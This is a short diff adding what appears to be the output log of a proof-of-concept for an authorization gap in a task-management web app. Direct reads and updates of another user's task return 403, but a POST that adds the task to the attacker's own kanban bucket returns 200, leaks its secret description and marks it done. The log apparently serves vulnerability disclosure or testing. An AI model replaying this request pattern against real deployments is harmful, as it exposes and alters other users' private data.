@@ -1,0 +1,11 @@
+exit code 0
+[*] victim=victimf0d786a5 project=1; attacker=attacker23c68487 project=2
+[*] victim task id=1, description=SECRET-59faaca37f7c80fb
+[*] attacker kanban view=8 done bucket=6
+[control] attacker GET /tasks/1 -> 403
+[control] attacker POST /tasks/1 done=true -> 403
+[control] permission rule holds: attacker can neither read nor update the task
+[gap] attacker POST /projects/2/views/8/buckets/6/tasks task_id=1 -> 200
+[gap] leaked description in response: True (SECRET-59faaca37f7c80fb)
+[gap] victim's task now done=True
+PROOF: OK
